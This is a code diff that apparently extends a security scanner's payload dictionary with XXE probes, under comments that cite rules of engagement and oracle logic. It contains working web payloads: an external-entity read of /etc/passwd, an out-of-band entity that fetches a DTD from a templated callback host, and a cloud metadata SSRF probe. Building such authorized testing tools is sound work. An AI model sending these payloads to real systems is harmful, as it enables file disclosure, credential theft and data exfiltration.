@@ -76,6 +76,31 @@ PAYLOADS: dict[str, str] = {
         '"uri":"http://169.254.169.254/latest/meta-data/",'
         '"target":"http://169.254.169.254/latest/meta-data/"}'
     ),
+    # --- xxe (read-only: external-entity file read + blind OOB exfil) ---------
+    # Deliberately NO entity-expansion / billion-laughs payload: that is a DoS,
+    # explicitly out of ROE. Each payload defines ONE external entity only.
+    #
+    # Classic in-band file read. The payload never contains the file's OWN
+    # content (`root:x:0:` / a win.ini marker), so a server that merely
+    # REFLECTS this body back can never satisfy the signature oracle -- a
+    # signature hit proves the parser actually resolved the external entity
+    # and read the file.
+    "xxe/classic-file-read": (
+        '<?xml version="1.0" encoding="UTF-8"?>'
+        '<!DOCTYPE data [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>'
+        '<data>&xxe;</data>'
+    ),
+    # Blind / out-of-band: fetch an attacker-hosted external DTD via a
+    # parameter entity. `{{oob_domain}}`/`{{oob_token}}` are substituted by
+    # `executor.run` from the wired OOB collaborator (an unguessable per-lead
+    # token + callback host). With no collaborator wired they stay literal and
+    # the oob oracle caps at weak (a lead), never EVIDENCE.
+    "xxe/oob-exfil": (
+        '<?xml version="1.0" encoding="UTF-8"?>'
+        '<!DOCTYPE data [<!ENTITY % ext SYSTEM '
+        '"http://{{oob_domain}}/{{oob_token}}.dtd"> %ext;]>'
+        '<data>probe</data>'
+    ),
 }
 
 
